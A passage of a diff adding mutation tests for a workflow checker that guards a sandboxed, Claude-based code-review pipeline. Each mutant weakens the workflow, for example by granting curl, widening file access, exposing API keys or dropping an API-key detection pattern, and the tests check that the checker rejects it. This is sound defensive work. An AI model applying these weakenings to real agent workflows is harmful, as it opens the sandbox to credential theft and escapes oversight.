+                 if (s.get("with") or {}).get("path") == ".agent")["with"]["name"] = "agent-patch"
+
+        def pr_failure_unsaid(wf):
+            js = job_steps(wf, "publish")
+            js.remove(step(wf, "publish", "pr-failed"))
+
+        def problem_without_the_push(wf):
+            wf["jobs"]["publish"]["outputs"]["problem"] = wf["jobs"]["publish"]["outputs"]["problem"].replace(
+                " || steps.push.outputs.problem", "")
+
         self.cases(((no_cap, "publish re-checks the open-PR cap"),
                     (draft_everywhere, "opens a draft exactly when"),
                     (no_draft, "opens a draft exactly when"), (swapped, "opens a draft exactly when"),
@@ -3590,7 +4107,875 @@ class ReviewComments(Checker):
                     (bodies_swapped, "opens an epic with the body `lots` composed, and one issue"),
                     (body_download_ignorable, "opens an epic with the body `lots` composed, and one issue"),
                     (push_main, "under refs/heads/agent/"),
-                    (pr_merge, "runs only known gh commands")))
+                    (pr_merge, "runs only known gh commands"),
+                    (candidate_unheld, "holds the synthesis' artefact name to the lane's five candidates"),
+                    (candidate_held_loosely, "holds the synthesis' artefact name to the lane's five candidates"),
+                    (candidate_by_another_name, "publish downloads the final candidate"),
+                    (pr_failure_unsaid, "says why the pull request could not be opened"),
+                    (problem_without_the_push, "publish's problem output carries")))
+
+
+class ReviewLoop(Checker):
+    """Review before publish (docs/agent-loop.md § Review before publish):
+    each rule of its graph, its sandboxes, its gates, its classifiers and its
+    synthesis turned red by a mutant of the checked-in workflow — and red for
+    that rule, not for another."""
+
+    KEY_SHAPE = "shape='(^|[^A-Za-z0-9_-])sk-(ant|or)-[A-Za-z0-9._~+/=-]{8,}'"
+    SANITIZE_NAME = "Re-prepend system bin dirs to PATH"
+    # The graph's edges, as agent-workflows.test.sh holds them.
+    EDGES = {"review-c1": ("route", "agent", "agent-opencode", "agent-epic"),
+             "openrouter-c1": ("route", "agent", "agent-opencode", "agent-epic"),
+             "openrouter-refute-c1": ("route", "review-c1", "openrouter-c1"),
+             "referee-c1": ("route", "review-c1", "openrouter-c1", "openrouter-refute-c1"),
+             "classify-c1": ("referee-c1", "openrouter-c1"), "review-c2": ("route", "classify-c1"),
+             "referee-c2": ("route", "referee-c1", "classify-c1", "review-c2"),
+             "classify-c2": ("referee-c2",), "review-c3": ("route", "classify-c2"),
+             "referee-c3": ("route", "referee-c2", "classify-c2", "review-c3"),
+             "final-verify": ("referee-c1", "referee-c2", "referee-c3", "agent"),
+             "conflict-resolve": ("route", "final-verify"),
+             "review-conflict": ("route", "final-verify", "conflict-resolve"),
+             "final-verify-conflict": ("final-verify", "conflict-resolve", "review-conflict"),
+             "synthesis": LOOP_JOBS, "body": ("synthesis",), "lots": ("synthesis",)}
+
+    def run_mutants(self, cases, jobs=(None,)):
+        for job in jobs:
+            for mutate, expect in cases:
+                with self.subTest(job=job, mutation=mutate.__name__):
+                    workflow = copy.deepcopy(BASE)
+                    if job is None:
+                        mutate(workflow)
+                        expected = expect
+                    else:
+                        mutate(workflow, job)
+                        expected = expect % {"job": job}
+                    self.assertNotEqual(workflow, BASE, "the mutant changed nothing")
+                    self.assert_fails_with(workflow, expected)
+
+    @staticmethod
+    def js(w, job):
+        return w["jobs"][job]["steps"]
+
+    @staticmethod
+    def claude(w, job):
+        return next(s for s in w["jobs"][job]["steps"] if "claude-code-action" in str(s.get("uses", "")))
+
+    def model_at(self, w, job):
+        return next(i for i, s in enumerate(self.js(w, job)) if "claude-code-action" in str(s.get("uses", "")))
+
+    @staticmethod
+    def needs(w, job):
+        n = w["jobs"][job].get("needs")
+        n = [n] if isinstance(n, str) else list(n or [])
+        w["jobs"][job]["needs"] = n
+        return n
+
+    def edit_after_model(self, w, job, edit):
+        """`edit(line) -> line or None` on every run line after the model step."""
+        for s in self.js(w, job)[self.model_at(w, job) + 1:]:
+            if "run" in s:
+                kept = [x for x in (edit(line) for line in s["run"].splitlines()) if x is not None]
+                s["run"] = "\n".join(kept) + "\n" if kept else "true\n"
+
+    def claude_copy(self):
+        return copy.deepcopy(self.claude(BASE, "review-c1"))
+
+    TRUSTED = "$RUNNER_TEMP/trusted/tree/.github/"
+
+    # --- the graph -----------------------------------------------------------
+    def test_an_edge_of_the_loop_cut_is_rejected(self):
+        for job, needs in self.EDGES.items():
+            for need in needs:
+                with self.subTest(job=job, need=need):
+                    workflow = copy.deepcopy(BASE)
+                    self.needs(workflow, job).remove(need)
+                    self.assert_fails_with(workflow, "job `%s` runs after" % job)
+
+    def test_a_loop_condition_widened_or_narrowed_is_rejected(self):
+        """Each job's whole condition: a referee under the kill switch, on a
+        salvaged build or past a failed review, a gate skipped on a salvaged
+        build, a synthesis that ran past a cancellation."""
+        def drop(clause):
+            def mutate(w, job):
+                cond = " ".join(str(w["jobs"][job]["if"]).split())
+                self.assertIn(clause, cond)
+                w["jobs"][job]["if"] = cond.replace(" && " + clause, "", 1)
+            mutate.__name__ = "drop " + clause[:30]
+            return mutate
+
+        def always(w, job):
+            w["jobs"][job]["if"] = str(w["jobs"][job]["if"]).replace("!cancelled()", "always()", 1)
+
+        def finished_too(w, job):
+            w["jobs"][job]["if"] = str(w["jobs"][job]["if"]).replace(
+                " }}", " && (needs.agent.outputs.finished || needs.agent-opencode.outputs.finished || "
+                       "needs.agent-epic.outputs.finished) == 'true' }}", 1)
+
+        cond = "job `%(job)s` runs on exactly its condition in the review loop"
+        self.run_mutants(((drop("needs.route.outputs.cycles != '0'"), cond),
+                          (drop("needs.review-c1.result == 'success'"), cond)), ("referee-c1", "openrouter-refute-c1"))
+        self.run_mutants(((drop("(needs.agent.outputs.finished || needs.agent-opencode.outputs.finished || "
+                                "needs.agent-epic.outputs.finished) == 'true'"), cond),),
+                         ("referee-c1", "openrouter-refute-c1", "conflict-resolve"))
+        self.run_mutants(((always, cond),), ("synthesis", "review-c2", "referee-c3", "final-verify-conflict"))
+        self.run_mutants(((finished_too, cond),), ("final-verify", "synthesis"))
+
+    def test_a_further_cycle_not_the_classifiers_call_is_rejected(self):
+        def review_ungated(w, job):
+            prev = "classify-c%d" % (int(job[-1]) - 1)
+            w["jobs"][job]["if"] = str(w["jobs"][job]["if"]).replace(
+                "needs.%s.outputs.next == 'true'" % prev, "needs.route.outputs.ready == 'true'")
+
+        def verdict_hardwired(w, job):
+            w["jobs"]["classify-c%d" % (int(job[-1]) - 1)]["outputs"]["next"] = "true"
+
+        def verdict_from_the_referee(w, job):
+            n = int(job[-1]) - 1
+            w["jobs"]["classify-c%d" % n]["outputs"]["next"] = "${{ needs.referee-c%d.outputs.next }}" % n
+
+        self.run_mutants(((review_ungated, "job `%(job)s` runs only when the classifier says a further cycle"),
+                          (verdict_hardwired, "decides the next cycle by the tested script alone"),
+                          (verdict_from_the_referee, "decides the next cycle by the tested script alone")),
+                         ("review-c2", "review-c3"))
+
+    # --- the referees and the conflict resolution: agent's sandbox ----------
+    def test_a_referee_outside_agents_sandbox_is_rejected(self):
+        def writes(w, job):
+            w["jobs"][job]["permissions"] = {"contents": "write"}
+
+        def pull_requests_write(w, job):
+            w["jobs"][job]["permissions"] = {"contents": "read", "pull-requests": "write"}
+
+        def curl(w, job):
+            st = self.claude(w, job)
+            st["with"]["claude_args"] = re.sub(r'(--allowedTools\s+"[^"]*)"', r'\1,Bash(curl *)"',
+                                               st["with"]["claude_args"], count=1)
+
+        def fence_off(w, job):
+            self.claude(w, job)["with"]["settings"] = '{"permissions":{"blockReadsOutsideWorkingDirectories":false}}'
+
+        def wider_reach(w, job):
+            self.claude(w, job)["with"]["claude_args"] += " --add-dir /"
+
+        def router_key(w, job):
+            next(s for s in self.js(w, job) if "run" in s).setdefault("env", {})["K"] = \
+                "${{ secrets.OPENROUTER_API_KEY }}"
+
+        def a_service(w, job):
+            w["jobs"][job]["services"] = {"db": {"image": "postgres@sha256:" + "0" * 64}}
+
+        def model_env(w, job):
+            self.claude(w, job).setdefault("env", {})["DATABASE_URL"] = "postgres://x@db.example.com/prod"
+
+        def model_carried_on(w, job):
+            self.claude(w, job)["continue-on-error"] = True
+
+        def on_the_dev_model(w, job):
+            st = self.claude(w, job)
+            st["with"]["claude_args"] = st["with"]["claude_args"].replace(
+                "${{ env.AGENT_REVIEW_MODEL }}", "${{ env.AGENT_DEV_MODEL }}", 1)
+
+        def checkout_moved(w, job):
+            step(w, job, "aside")["run"] = step(w, job, "aside")["run"].replace(
+                'test "$(git rev-parse HEAD)" = "$BASE"\n', "", 1)
+
+        self.run_mutants(((writes, "job `%(job)s` holds exactly contents: read"),
+                          (pull_requests_write, "job `%(job)s` declares no write permission"),
+                          (curl, "`%(job)s`'s --allowedTools are exactly agent's grant"),
+                          (fence_off, "the model step's inline settings in `%(job)s` are exactly"),
+                          (wider_reach, "the model step in `%(job)s` passes only"),
+                          (router_key, "job `%(job)s` references exactly the secrets it may hold"),
+                          (a_service, "job `%(job)s` starts no service containers"),
+                          (model_env, "the model step in `%(job)s` is `model`, on the implicit success(), handed no env"),
+                          (model_carried_on, "the model step in `%(job)s` is `model`, on the implicit success()"),
+                          (on_the_dev_model, "the Claude step in `%(job)s` runs its role's model"),
+                          (checkout_moved, "job `%(job)s` sets the base aside straight after the checkout")),
+                         SANDBOX_JOBS)
+
+    def test_a_candidate_stamped_where_the_model_could_reach_is_rejected(self):
+        """`good` is stamped by a step after the model, on the base's scripts
+        set aside before the checkout could hold model-written code (vela
+        ledger #13, #20, and the aside pattern)."""
+        def boundary_from_the_checkout(w, job):
+            self.edit_after_model(w, job, lambda line: line.replace(self.TRUSTED + "agent-write-boundary",
+                                                                    ".github/agent-write-boundary"))
+
+        def set_aside_too_late(w, job):
+            js = self.js(w, job)
+            st = step(w, job, "aside")
+            js.remove(st)
+            js.insert(self.model_at(w, job) + 1, st)
+
+        def without(script):
+            def mutate(w, job):
+                self.edit_after_model(w, job, lambda line: None if self.TRUSTED + script in line else line)
+            mutate.__name__ = "without " + script
+            return mutate
+
+        def no_tripwire(w, job):
+            self.edit_after_model(w, job, lambda line: None if line.strip() == self.KEY_SHAPE else line)
+
+        def uploaded_before_the_stamp(w, job):
+            js = self.js(w, job)
+            up = next(s for s in js if str((s.get("with") or {}).get("name", "")).startswith("candidate-")
+                      and str(s.get("uses", "")).startswith("actions/upload-artifact@"))
+            js.remove(up)
+            js.insert(self.model_at(w, job) + 1, up)
+
+        def no_sanitiser(w, job):
+            js = self.js(w, job)
+            js.remove(next(s for s in js if s.get("name") == self.SANITIZE_NAME))
+
+        def uploaded_whatever_the_stamp(w, job):
+            # The candidate uploaded on any non-cancelled run: a stamp step
+            # that failed before deleting an invalid patch would ship it.
+            up = next(s for s in self.js(w, job) if str((s.get("with") or {}).get("name", "")).startswith("candidate-")
+                      and str(s.get("uses", "")).startswith("actions/upload-artifact@"))
+            up["if"] = "${{ !cancelled() }}"
+
+        def stamp_ignorable(w, job):
+            step(w, job, "good")["continue-on-error"] = True
+
+        def invalid_not_refused(w, job):
+            js = self.js(w, job)
+            js.remove(next(s for s in js if s.get("name") == "Refuse an invalid candidate"))
+
+        def the_deny_list_kept(w, job):
+            st = step(w, job, "prepare")
+            st["run"] = st["run"].replace('rm -f "$RUNNER_TEMP/epic/claims-deny.json"\n', "", 1)
+
+        def manifest_of_another_cycle(w, job):
+            st = step(w, job, "good")
+            st["run"] = re.sub(r"manifest --dir \"\$OUT\" --cycle \S+", 'manifest --dir "$OUT" --cycle 9', st["run"], count=1)
+
+        self.run_mutants(((boundary_from_the_checkout,
+                           "job `%(job)s` runs nothing from the checkout's .github/ once it may hold model-written code"),
+                          (set_aside_too_late, "job `%(job)s` sets the base's boundary, allowlist, migration check"),
+                          (without("agent-write-boundary"), "job `%(job)s` stamps its candidate with the write boundary"),
+                          (without("agent-migration-check"),
+                           "job `%(job)s` stamps its candidate with the migration check"),
+                          (without("agent-plan-epic"), "job `%(job)s` stamps its candidate with the epic attribution"),
+                          (no_tripwire, "job `%(job)s` scans its candidate for a key shape after the model"),
+                          (uploaded_before_the_stamp, "job `%(job)s` uploads its candidate once"),
+                          (no_sanitiser, "job `%(job)s` sanitises the environment by agent's exact step"),
+                          (uploaded_whatever_the_stamp, "job `%(job)s` uploads its candidate once"),
+                          (stamp_ignorable, "no step of `%(job)s` but its diagnostics can fail"),
+                          (invalid_not_refused, "job `%(job)s` fails when its candidate was stamped invalid"),
+                          (the_deny_list_kept, "job `%(job)s` deletes route's claim deny-list"),
+                          (manifest_of_another_cycle, "job `%(job)s` stamps its candidate's manifest after the model")),
+                         SANDBOX_JOBS)
+
+    def test_a_referee_settling_findings_it_was_not_handed_is_rejected(self):
+        def ledger_elsewhere(w, job):
+            st = step(w, job, "ledger")
+            st["run"] = st["run"].replace('--findings "$RUNNER_TEMP/trusted/findings.json"',
+                                          "--findings .agent-referee/findings.json", 1)
+
+        def ledger_of_another_cycle(w, job):
+            st = step(w, job, "ledger")
+            st["run"] = re.sub(r"ledger (.*) --cycle \S+", r"ledger \1 --cycle 9", st["run"], count=1)
+
+        def rendered_after(w, job):
+            js = self.js(w, job)
+            st = step(w, job, "prepare")
+            js.remove(st)
+            js.insert(self.model_at(w, job) + 1, st)
+
+        def renamed(w, job):
+            up = next(s for s in self.js(w, job) if (s.get("with") or {}).get("name") == "candidate-c" + job[-1])
+            up["with"]["name"] = "candidate-c%d" % (int(job[-1]) % 3 + 1)
+
+        self.run_mutants(((ledger_elsewhere, "job `%(job)s` normalises the model's ledger"),
+                          (ledger_of_another_cycle, "job `%(job)s` normalises the model's ledger"),
+                          (rendered_after, "job `%(job)s` renders its findings as quoted data before the model"),
+                          (renamed, "job `%(job)s` uploads its candidate once, as `candidate-c")),
+                         REFEREE_JOBS)
+
+    # --- the gates: model-free, gate.yml's gate -----------------------------
+    def test_a_gate_weakened_is_rejected(self):
+        def run_step(w, job, sid):
+            return step(w, job, sid)
+
+        def with_a_model(w, job):
+            self.js(w, job).append(self.claude_copy())
+
+        def writes(w, job):
+            w["jobs"][job]["permissions"] = {"contents": "write"}
+
+        def harness_dropped(w, job):
+            self.js(w, job).remove(run_step(w, job, "gate-harness"))
+
+        def gate_ready_dropped(w, job):
+            self.js(w, job).remove(run_step(w, job, "gate-ready"))
+
+        def all_moved(w, job):
+            run_step(w, job, "gate")["working-directory"] = "src"
+
+        def all_with_env(w, job):
+            run_step(w, job, "gate")["env"] = {"CI": "false"}
+
+        def pins_dropped(w, job):
+            self.js(w, job).remove(run_step(w, job, "pins"))
+
+        def pins_after_apply(w, job):
+            js = self.js(w, job)
+            st = run_step(w, job, "pins")
+            js.remove(st)
+            js.insert(js.index(run_step(w, job, "apply")) + 1, st)
+
+        def gate_ignorable(w, job):
+            run_step(w, job, "gate")["continue-on-error"] = True
+
+        def checkout_script_after_apply(w, job):
+            self.js(w, job).append({"name": "mutant", "run": "python3 -I .github/agent-review-cycle --help\n"})
+
+        def a_model_key(w, job):
+            run_step(w, job, "gate").setdefault("env", {})["K"] = "${{ secrets.ANTHROPIC_API_KEY }}"
+
+        def gate_unbounded(w, job):
+            del run_step(w, job, "gate")["timeout-minutes"]
+
+        def harness_too_long(w, job):
+            run_step(w, job, "gate-harness")["timeout-minutes"] = 60
+
+        def verdict_skippable(w, job):
+            step(w, job, "verdict")["if"] = "success()"
+
+        def parent_after_the_pins(w, job):
+            js = self.js(w, job)
+            st = step(w, job, "parent")
+            js.remove(st)
+            js.insert(js.index(step(w, job, "pins")) + 1, st)
+
+        def no_parent(w, job):
+            self.js(w, job).remove(step(w, job, "parent"))
+
+        every = "job `%(job)s` runs every command gate.yml runs"
+        self.run_mutants(((with_a_model, "job `%(job)s` runs no model and holds no model credential"),
+                          (writes, "job `%(job)s` holds exactly contents: read: no write token"),
+                          (harness_dropped, every), (gate_ready_dropped, every), (all_moved, every),
+                          (all_with_env, every), (pins_dropped, every), (pins_after_apply, every),
+                          (gate_ignorable, "no step in `%(job)s` can fail without failing the gate"),
+                          (checkout_script_after_apply,
+                           "job `%(job)s` runs nothing from the checkout's .github/ once the candidate is applied"),
+                          (a_model_key, "job `%(job)s` references exactly the secrets it may hold"),
+                          (gate_unbounded, "job `%(job)s` bounds each gate step on its own"),
+                          (harness_too_long, "job `%(job)s` bounds each gate step on its own"),
+                          (verdict_skippable, "job `%(job)s` records the gate's verdict last"),
+                          (parent_after_the_pins, "job `%(job)s` checks out the parent it gates on after select"),
+                          (no_parent, "job `%(job)s` checks out the parent it gates on after select")),
+                         GATE_JOBS)
+
+    def test_the_gate_timeouts_cut_back_are_rejected(self):
+        for job, minutes in (("final-verify", 150), ("final-verify-conflict", 75)):
+            with self.subTest(job=job):
+                self.assert_fails_with(mutated(lambda w: w["jobs"][job].__setitem__("timeout-minutes", minutes)),
+                                       "job `%s` is bounded at" % job)
+
+    def test_a_refused_resolution_recorded_as_a_gate_is_rejected(self):
+        """A resolution final-verify-conflict's stamp refused is `refused`,
+        which the synthesis never chooses — never a `failed` gate it would."""
+        def verdict(w):
+            return step(w, "final-verify-conflict", "verdict")
+
+        def as_failed(w):
+            verdict(w)["run"] = verdict(w)["run"].replace('echo "gate=refused"', 'echo "gate=failed"', 1)
+
+        def unread(w):
+            del verdict(w)["env"]["SELECT"]
+
+        for mutation in (as_failed, unread):
+            with self.subTest(mutation=mutation.__name__):
+                self.assert_fails_with(mutated(mutation),
+                                       "job `final-verify-conflict` records a resolution its stamp refused as `refused`")
+
+    def test_final_verify_choosing_off_the_stamp_is_rejected(self):
+        """The newest candidate the stamp vouches for, an older one when it
+        does not — named in `refused`, never a failed step — and the parent
+        read before the candidate lands (vela ledger #18, #23; R4)."""
+        def sel(w):
+            return step(w, "final-verify", "select")
+
+        def parent_after(w):
+            js = self.js(w, "final-verify")
+            st = sel(w)
+            js.remove(st)
+            js.insert(js.index(step(w, "final-verify", "apply")) + 1, st)
+
+        def refusal_fails(w):
+            sel(w)["run"] = sel(w)["run"].replace(
+                '"$RUNNER_TEMP/cands/candidate-c$n" --base "$BASE_SHA"; then',
+                '"$RUNNER_TEMP/cands/candidate-c$n" --base "$BASE_SHA"; then :; else exit 1; fi; if true; then', 1)
+
+        def oldest_first(w):
+            sel(w)["run"] = sel(w)["run"].replace("for n in 3 2 1; do", "for n in 1 2 3; do", 1)
+
+        def unvouched(w):
+            sel(w)["run"] = sel(w)["run"].replace(
+                'if python3 -I .github/agent-review-stamp vouch --dir "$RUNNER_TEMP/cands/candidate-c$n" '
+                '--base "$BASE_SHA"; then', "if true; then", 1)
+
+        def refused_unsaid(w):
+            sel(w)["run"] = sel(w)["run"].replace('refused="${refused:+$refused,}candidate-c$n"\n', "", 1)
+
+        def a_failed_referees_candidate(w):
+            sel(w)["run"] = sel(w)["run"].replace('if [ "${!var}" != success ]; then continue; fi\n', "", 1)
+
+        def refused_dropped(w):
+            del w["jobs"]["final-verify"]["outputs"]["refused"]
+
+        def refused_from_a_file(w):
+            w["jobs"]["final-verify"]["outputs"]["refused"] = "${{ steps.verdict.outputs.refused }}"
+
+        def result_from_a_file(w):
+            sel(w)["env"]["R3"] = "${{ steps.x.outputs.r3 }}"
+
+        newest = "final-verify gates the newest candidate a successful referee uploaded and the stamp vouches for"
+        self.run_mutants(((parent_after, "final-verify outputs the parent it gated on, read before the candidate"),
+                          (refusal_fails, newest), (oldest_first, newest), (unvouched, newest),
+                          (refused_unsaid, newest), (a_failed_referees_candidate, newest),
+                          (refused_dropped, "final-verify hands on the parent, the base, the candidate"),
+                          (refused_from_a_file, "final-verify hands on the parent, the base, the candidate"),
+                          (result_from_a_file, "final-verify's select reads each referee's result")))
+
+    def test_final_verify_select_run_vouches_newest_first_and_names_the_refused(self):
+        """The checked-in select step, run with a stand-in git and stamp: a
+        candidate the stamp refuses is passed over and named, an older one
+        gated, and the step exits 0 — then the allow case, every candidate
+        vouched, gates the newest and refuses nothing."""
+        sel = step(BASE, "final-verify", "select")
+        for vouched, results, want, refused in (
+                ("candidate-c1", ("success", "success", "success"), "candidate-c1", "candidate-c3,candidate-c2"),
+                ("candidate-c1 candidate-c2 candidate-c3", ("success", "success", "success"), "candidate-c3", ""),
+                ("", ("success", "failure", "skipped"), "agent-patch", "candidate-c1")):
+            with self.subTest(vouched=vouched, results=results), tempfile.TemporaryDirectory() as tmp:
+                t = Path(tmp)
+                (t / "bin").mkdir()
+                (t / "bin/git").write_text('#!/bin/sh\n[ "$1" = rev-parse ] && echo %s\nexit 0\n' % ("a" * 40))
+                (t / "bin/python3").write_text('#!/bin/sh\ncase " $VOUCHED " in *" $(basename "$5") "*) exit 0 ;; '
+                                               'esac\nexit 1\n')
+                for f in ("git", "python3"):
+                    (t / "bin" / f).chmod(0o755)
+                for c in ("agent-patch", "candidate-c1", "candidate-c2", "candidate-c3"):
+                    (t / "rt/cands" / c).mkdir(parents=True)
+                    (t / "rt/cands" / c / "agent.patch").write_text(c + "\n")
+                env = {"PATH": str(t / "bin") + os.pathsep + os.defpath, "RUNNER_TEMP": str(t / "rt"),
+                       "GITHUB_OUTPUT": str(t / "out"), "BASE_SHA": "b" * 40, "DEFAULT_BRANCH": "main",
+                       "VOUCHED": vouched, "R1": results[0], "R2": results[1], "R3": results[2]}
+                result = run_bash(sel["run"], tmp, env)
+                self.assertEqual(result.returncode, 0, result.stderr)
+                out = dict(l.split("=", 1) for l in (t / "out").read_text().splitlines())
+                self.assertEqual((out["candidate"], out["refused"]), (want, refused))
+                self.assertEqual((t / "rt/aside/chosen.patch").read_text(), want + "\n")
+
+    # --- the classifiers ------------------------------------------------------
+    def test_a_classifier_weakened_is_rejected(self):
+        def cycle_step(w, job):
+            return step(w, job, "classify")
+
+        def no_cap(w, job):
+            st = cycle_step(w, job)
+            st["run"] = re.sub(r' --max "\$MAX"', "", st["run"], count=1)
+
+        def cap_from_elsewhere(w, job):
+            cycle_step(w, job)["env"]["MAX"] = "3"
+
+        def other_script(w, job):
+            st = cycle_step(w, job)
+            st["run"] = st["run"].replace("-I .github/agent-review-cycle", "-I .github/agent-review-cycle.py", 1)
+
+        def other_classes(w, job):
+            st = cycle_step(w, job)
+            st["run"] = st["run"].replace("--classes .github/agent-review-classes", "--classes .agent/classes", 1)
+
+        def other_cycle(w, job):
+            st = cycle_step(w, job)
+            st["run"] = re.sub(r"--cycle \S+ --max", "--cycle 9 --max", st["run"], count=1)
+
+        def own_token(w, job):
+            cycle_step(w, job).setdefault("env", {})["GH_TOKEN"] = "${{ secrets.GITHUB_TOKEN }}"
+
+        def extra_upload(w, job):
+            up = copy.deepcopy(next(s for s in self.js(w, job)
+                                    if str(s.get("uses", "")).startswith("actions/upload-artifact@")))
+            up["with"]["name"] = "agent-review"
+            self.js(w, job).append(up)
+
+        def with_a_model(w, job):
+            self.js(w, job).append(self.claude_copy())
+
+        copy_line = 'cp "$RUNNER_TEMP/cycle.out" "$RUNNER_TEMP/delta/verdict.txt"\n'
+
+        def no_verdict(w, job):
+            st = cycle_step(w, job)
+            self.assertIn(copy_line, st["run"])
+            st["run"] = st["run"].replace(copy_line, "", 1)
+
+        def verdict_before_contract(w, job):
+            st = cycle_step(w, job)
+            st["run"] = st["run"].replace(copy_line, "", 1).replace(
+                'case "$next:$reason" in', copy_line.strip() + '\ncase "$next:$reason" in', 1)
+
+        def uploaded_before_verdict(w, job):
+            js = self.js(w, job)
+            up = next(s for s in js if str(s.get("uses", "")).startswith("actions/upload-artifact@"))
+            js.remove(up)
+            js.insert(js.index(cycle_step(w, job)), up)
+
+        def no_carry(w, job):
+            st = cycle_step(w, job)
+            st["run"] = st["run"].replace(' --carry-out "$RUNNER_TEMP/delta/carried.json"', "", 1)
+
+        def contract_widened(w, job):
+            st = cycle_step(w, job)
+            st["run"] = st["run"].replace("true:delta_rereview|", "true:*|", 1)
+
+        decides = "job `%(job)s` decides the next cycle by the tested script alone"
+        self.run_mutants(((no_carry, decides), (no_cap, decides), (cap_from_elsewhere, decides),
+                          (other_script, decides), (other_classes, decides), (other_cycle, decides),
+                          (contract_widened, decides),
+                          (no_verdict, "job `%(job)s` puts its whole verdict in the delta"),
+                          (verdict_before_contract, "job `%(job)s` puts its whole verdict in the delta"),
+                          (uploaded_before_verdict, "job `%(job)s` puts its whole verdict in the delta"),
+                          (own_token, "job `%(job)s` holds exactly contents: read and references no secret"),
+                          (extra_upload, "job `%(job)s` uploads the delta it measured"),
+                          (with_a_model, "job `%(job)s` runs no model")),
+                         CLASSIFY_JOBS)
+
+    def test_a_later_cycle_not_handed_what_was_carried_forward_is_rejected(self):
+        carried_line = 'findings+=(--findings "$RUNNER_TEMP/in/carried/carried.json")\n'
+
+        def no_carried_findings(w):
+            st = step(w, "classify-c2", "classify")
+            self.assertIn(carried_line, st["run"])
+            st["run"] = st["run"].replace(carried_line, "", 1)
+
+        def no_carried_download(w):
+            js = self.js(w, "classify-c2")
+            for s in [s for s in js if (s.get("with") or {}).get("name") == "delta-c1"]:
+                js.remove(s)
+
+        def carried_download_conditional(w):
+            st = next(s for s in self.js(w, "classify-c2") if (s.get("with") or {}).get("name") == "delta-c1")
+            st["if"] = "needs.referee-c1.result == 'success'"
+
+        self.run_mutants(((no_carried_findings, "job `classify-c2` decides the next cycle by the tested script alone"),
+                          (no_carried_download, "job `classify-c2` is handed what the previous cycle carried forward"),
+                          (carried_download_conditional,
+                           "job `classify-c2` is handed what the previous cycle carried forward")))
+
+        def referee_without_carry(w, job):
+            st = step(w, job, "prepare")
+            self.assertIn(' --carried "$RUNNER_TEMP/in/delta/carried.json"', st["run"])
+            st["run"] = st["run"].replace(' --carried "$RUNNER_TEMP/in/delta/carried.json"', "", 1)
+
+        self.run_mutants(((referee_without_carry, "job `%(job)s` hands its referee what the previous cycle carried"),),
+                         ("referee-c2", "referee-c3"))
+
+        def referee_c1_with_carry(w):
+            st = step(w, "referee-c1", "prepare")
+            st["run"] = st["run"].replace(" --out-md", ' --carried "$RUNNER_TEMP/in/delta/carried.json" --out-md', 1)
+
+        self.run_mutants(((referee_c1_with_carry, "job `referee-c1` hands its referee no carry"),))
+
+    # --- the synthesis: token-less, scanned, the one comment ----------------
+    def test_the_synthesis_weakened_is_rejected(self):
+        def syn(w):
+            return self.js(w, "synthesis")
+
+        def scan_steps(w):
+            return [s for s in syn(w) if self.KEY_SHAPE in str(s.get("run", ""))]
+
+        def upload(w):
+            return next(s for s in syn(w) if str(s.get("uses", "")).startswith("actions/upload-artifact@"))
+
+        def writer(w):
+            return next(s for s in syn(w) if ".github/agent-review-synthesis" in str(s.get("run", "")))
+
+        def own_token(w):
+            next(s for s in syn(w) if "run" in s).setdefault("env", {})["GH_TOKEN"] = "${{ secrets.GITHUB_TOKEN }}"
+
+        def pull_requests_write(w):
+            w["jobs"]["synthesis"]["permissions"] = {"contents": "read", "pull-requests": "write"}
+
+        def no_scan(w):
+            for s in scan_steps(w):
+                s["run"] = s["run"].replace(self.KEY_SHAPE, "shape=never")
+
+        def scan_after_upload(w):
+            js = syn(w)
+            for s in scan_steps(w):
+                js.remove(s)
+                js.append(s)
+
+        def scan_ignorable(w):
+            for s in scan_steps(w):
+                s["continue-on-error"] = True
+
+        def posts_itself(w):
+            syn(w).append({"name": "mutant", "run": 'gh pr comment 1 --body-file "$RUNNER_TEMP/x.md"\n'})
+
+        def with_a_model(w):
+            syn(w).append(self.claude_copy())
+
+        def results_from_a_file(w):
+            raw = yaml.safe_dump(w["jobs"]["synthesis"]["steps"]).replace("needs.referee-c1.result",
+                                                                          "steps.read.outputs.r")
+            w["jobs"]["synthesis"]["steps"] = yaml.safe_load(raw)
+
+        def two_uploads(w):
+            syn(w).append(copy.deepcopy(upload(w)))
+
+        def verdict_hardwired(w):
+            w["jobs"]["synthesis"]["outputs"]["degraded"] = "false"
+
+        def decision_elsewhere(w):
+            w["jobs"]["synthesis"]["outputs"]["parent"] = "${{ github.sha }}"
+
+        def what_ran_from_the_configuration(w):
+            w["jobs"]["synthesis"]["outputs"]["refereed"] = "${{ needs.route.outputs.cycles }}"
+
+        def what_ran_dropped(w):
+            del w["jobs"]["synthesis"]["outputs"]["gated"]
+
+        def unknown_script(w):
+            st = step(w, "synthesis", "decide")
+            st["run"] = st["run"].replace(".github/agent-review-decide", ".agent/decide", 1)
+
+        def no_degraded_flag(w):
+            st = writer(w)
+            st["run"] = re.sub(r' --degraded "\$DEGRADED"', "", st["run"], count=1)
+
+        def no_published_flag(w):
+            st = writer(w)
+            st["run"] = st["run"].replace(' --artifact "$ARTIFACT"', "", 1)
+
+        def gate_of_the_first_candidate_only(w):
+            # The resolution's gate dropped: a failed conflict gate would
+            # publish with no "Gate failed" in the comment.
+            writer(w)["env"]["GATE"] = "${{ needs.final-verify.outputs.gate }}"
+
+        def unverified_dropped(w):
+            st = writer(w)
+            st["run"] = st["run"].replace(' --unverified "$UNVERIFIED"', "", 1)
+
+        def unverified_hardwired(w):
+            writer(w)["env"]["UNVERIFIED"] = ""
+
+        def reasons_elsewhere(w):
+            st = writer(w)
+            st["run"] = st["run"].replace('--draft-reasons "$RUNNER_TEMP/draft-reasons.txt"',
+                                          '--draft-reasons "$RUNNER_TEMP/other.txt"', 1)
+
+        def refused_unheard(w):
+            del step(w, "synthesis", "decide")["env"]["FV_REFUSED"]
+
+        def refused_from_elsewhere(w):
+            step(w, "synthesis", "decide")["env"]["FV_REFUSED"] = ""
+
+        def a_result_unheard(w):
+            del step(w, "synthesis", "decide")["env"]["R_REFEREE_C2"]
+
+        def decide_ignorable(w):
+            step(w, "synthesis", "decide")["continue-on-error"] = True
+
+        self.run_mutants(((unverified_dropped, "job `synthesis` runs the synthesis once, with exactly"),
+                          (unverified_hardwired, "job `synthesis` tells the synthesis what is published"),
+                          (reasons_elsewhere, "job `synthesis` tells the synthesis what is published"),
+                          (own_token, "job `synthesis` holds exactly contents: read and references no secret"),
+                          (pull_requests_write, "job `synthesis` holds exactly contents: read"),
